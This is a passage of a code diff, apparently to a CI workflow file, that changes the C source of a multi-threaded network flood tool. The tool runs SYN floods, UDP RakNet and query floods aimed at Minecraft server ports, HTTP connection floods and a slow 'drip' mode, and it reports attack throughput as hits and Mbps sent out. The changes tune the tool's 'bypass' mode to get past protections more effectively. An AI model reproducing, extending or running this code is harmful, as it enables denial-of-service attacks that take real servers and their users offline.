+                          } else if (r < 0 && errno != EAGAIN && errno != EWOULDBLOCK && errno != EINTR) {
+                              slot_close(s, ep); continue;
+                          }
                       }
 
-                      int dead = 0;
-                      while (s->off < plen) {
-                          ssize_t w;
-          #ifndef NO_TLS
-                          if (s->ssl) {
-                              w = SSL_write(s->ssl, pbuf + s->off, plen - s->off);
-                              if (w <= 0) {
-                                  int se = SSL_get_error(s->ssl, (int)w);
-                                  if (se == SSL_ERROR_WANT_WRITE || se == SSL_ERROR_WANT_READ) break;
-                                  dead = 1;
-                                  break;
-                              }
-                          } else
-          #endif
-                          {
-                              w = write(s->fd, pbuf + s->off, (size_t)(plen - s->off));
-                              if (w < 0) {
-                                  if (errno == EAGAIN || errno == EWOULDBLOCK) break;
-                                  if (errno == EINTR) continue;
-                                  dead = 1;
-                                  break;
-                              }
-                          }
-                          s->off += (int)w;
-                          s->sent += (int)w;
-                          atomic_fetch_add_explicit(&g_bytes, (ull)w, memory_order_relaxed);
-                          atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
-                          if (one_shot) break;
-                          if (s->sent >= FLOW_BUDGET) { dead = 1; break; }
+                      if (s->mode == SM_DRIP) {
+                          drip_pump(s, a, ep, dripbuf, driplen, &st, now);
+                          continue;
                       }
-                      if (dead) { slot_close(s, ep); continue; }
 
-                      if (s->off >= plen) {
-                          if (one_shot) {
-                              if (s->deadline > s->born + 500) s->deadline = s->born + 500;
-                          } else {
-                              s->off = 0;
-                          }
+                      if (one_shot) {
+                          pump(s, a, ep, pbuf, plen, &st, now, 1);
+                      } else if (s->off > 0 || now >= s->next_write) {
+                          pump(s, a, ep, pbuf, plen, &st, now, 0);
+                      } else {
+                          arm_in(s, ep);
                       }
-                      slot_arm(s, ep);
                   }
 
+                  /* maintenance: ramp, drip ticks, deferred writers, reopens */
+                  act = one_shot ? BSLOT : ramp_active(t0);
                   int opened = 0;
-                  for (int i = 0; i < BSLOT && opened < 96; i++) {   /* 96 opens/tick (was 32) */
+                  for (int i = 0; i < BSLOT && opened < 96; i++) {
                       bslot_t *s = &sl[i];
                       if (s->fd >= 0 && now >= s->deadline) slot_close(s, ep);
-                      if (s->state == 0) { slot_open(s, a, ep, &st); opened++; }
+                      if (s->fd >= 0 && s->state == 3) {
+                          if (s->mode == SM_DRIP) {
+                              drip_pump(s, a, ep, dripbuf, driplen, &st, now);
+                          } else if (!one_shot && s->off == 0 && now >= s->next_write) {
+                              pump(s, a, ep, pbuf, plen, &st, now, 0);
+                          }
+                      }
+                      if (s->state == 0 && i < act) {
+                          slot_open(s, a, ep, i, driplen);
+                          opened++;
+                      }
                   }
-                  if (!n && !opened) usleep(100);   /* short idle nap (was 2000) */
+
+                  if (!nev && !opened) usleep(100);
               }
+
               for (int i = 0; i < BSLOT; i++) if (sl[i].fd >= 0) slot_close(&sl[i], ep);
           #ifndef NO_TLS
               if (a->session) { SSL_SESSION_free(a->session); a->session = NULL; }
           #endif
-              close(ep); free(pbuf); free(sl);
+              close(ep);
+              free(pbuf); free(scratch); free(dripbuf); free(sl);
               return NULL;
           }
 
-          /* ── bypass_udp_thread, mc_thread, http_thread, stats_thread — unchanged ── */
+          /* ── bypass_udp_thread, mc_thread, http_thread, stats_thread ── */
 
           static void *bypass_udp_thread(void *p)
           {
@@ -940,8 +1330,10 @@ jobs:
           #ifndef NO_TLS
                           if (g_tls && c->ssl) {
                               r = SSL_read(c->ssl, c->rbuf, RBUF_SZ);
-                              if (r > 0) { build_req(c); c->state = ST_WR; arm(c, EPOLLOUT); }
-                              else {
+                              if (r > 0) {
+                                  atomic_fetch_add_explicit(&g_rbytes, (ull)r, memory_order_relaxed);
+                                  build_req(c); c->state = ST_WR; arm(c, EPOLLOUT);
+                              } else {
                                   int se = SSL_get_error(c->ssl, (int)r);
                                   if (se == SSL_ERROR_WANT_READ)      { }
                                   else if (se == SSL_ERROR_WANT_WRITE) arm(c, EPOLLOUT);
@@ -951,7 +1343,10 @@ jobs:
           #endif
                           {
                               r = read(c->fd, c->rbuf, RBUF_SZ);
-                              if (r > 0) { build_req(c); c->state = ST_WR; arm(c, EPOLLOUT); }
+                              if (r > 0) {
+                                  atomic_fetch_add_explicit(&g_rbytes, (ull)r, memory_order_relaxed);
+                                  build_req(c); c->state = ST_WR; arm(c, EPOLLOUT);
+                              }
                               else if (r == 0) conn_start(c);
                               else if (r < 0 && errno != EAGAIN && errno != EWOULDBLOCK && errno != EINTR) conn_start(c);
                           }
@@ -971,14 +1366,15 @@ jobs:
           static void *stats_thread(void *p)
           {
               (void)p;
-              ull lb = 0, le = 0;
+              ull lb = 0, le = 0, lr = 0;
               while (g_run) {
                   sleep(1);
-                  ull b = atomic_load(&g_bytes), ev = atomic_load(&g_events);
-                  printf("[zku] %10llu/s  %9.1f Mbps  %.2f GB  %llu hits\n",
-                         ev - le, (double)(b - lb) * 8.0 / 1e6, b / 1e9, ev);
+                  ull b = atomic_load(&g_bytes), ev = atomic_load(&g_events), rb = atomic_load(&g_rbytes);
+                  printf("[zku] TX %8.1f Mbps | RX %8.1f Mbps | %8llu/s hits | %.2f GB out\n",
+                         (double)(b - lb) * 8.0 / 1e6, (double)(rb - lr) * 8.0 / 1e6,
+                         ev - le, b / 1e9);
                   fflush(stdout);
-                  lb = b; le = ev;
+                  lb = b; le = ev; lr = rb;
               }
               return NULL;
           }
@@ -1017,7 +1413,6 @@ jobs:
               g_ctx = SSL_CTX_new(TLS_client_method());
               if (g_ctx) {
                   SSL_CTX_set_verify(g_ctx, SSL_VERIFY_NONE, NULL);
-                  /* ── session resumption setup ── */
                   SSL_CTX_set_session_cache_mode(g_ctx,
                       SSL_SESS_CACHE_CLIENT | SSL_SESS_CACHE_NO_INTERNAL_STORE);
                   SSL_CTX_set_mode(g_ctx, SSL_MODE_RELEASE_BUFFERS);
@@ -1043,8 +1438,7 @@ jobs:
                   for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
               }
               else if (!strcmp(mode, "bypass")) {
-                  int nt = ncpu * 8; if (nt < 24) nt = 24; if (nt > 128) nt = 128;   /* ↑ from ncpu*6 */
-                  int udponly = (port == 19132 || port == 19133);
+                  int nt = ncpu * 8; if (nt < 24) nt = 24; if (nt > 128) nt = 128;
                   barg_t *args = (barg_t*)calloc((size_t)nt, sizeof(barg_t));
                   targ_t ta = { .dst = dst };
                   pthread_t th[256];
@@ -1054,6 +1448,9 @@ jobs:
                       args[i].host = host;
                       args[i].port = port;
                       args[i].strat = pick_strat(i, port);
+                      args[i].harvest_reads = 3;
+                      args[i].pipe_cur = 8;
+                      args[i].pipe_last = 0;
                       if (args[i].strat == BP_RAKNET || args[i].strat == BP_QUERY)
                           pthread_create(&th[k++], NULL, bypass_udp_thread, &args[i]);
                       else
@@ -1062,8 +1459,8 @@ jobs:
                   int ns = nt / 4;
                   if (ns < 2) ns = 2;
                   for (int i = 0; i < ns && k < 256; i++) pthread_create(&th[k++], NULL, syn_thread, &ta);
-                  printf("[zku] bypass %s:%d flows=%d thr=%d dur=%ld session-res=1 pipe=%d/%d post=%dB\n",
-                         host, port, BSLOT * nt, k, dur, PIPE_GET, PIPE_POST, POST_BODY);
+                  printf("[zku] bypass3 %s:%d flows=%d thr=%d dur=%ld cookies=1 aimd=1 ramp=%ds drip=12.5%% resume=1\n",
+                         host, port, BSLOT * nt, k, dur, RAMP_MS / 1000);
                   for (long s = 0; s < dur && g_run; s++) sleep(1);
                   g_run = 0;
                   for (int i = 0; i < k; i++) pthread_join(th[i], NULL);
@@ -1144,7 +1541,7 @@ jobs:
 
               g_run = 0;
               pthread_join(stid, NULL);
-              printf("\nTOTAL: %.2f GB, %llu hits\n", atomic_load(&g_bytes) / 1e9, atomic_load(&g_events));
+              printf("\nTOTAL: %.2f GB out, %llu hits\n", atomic_load(&g_bytes) / 1e9, atomic_load(&g_events));
           #ifndef NO_TLS
               if (g_ctx) SSL_CTX_free(g_ctx);
           #endif
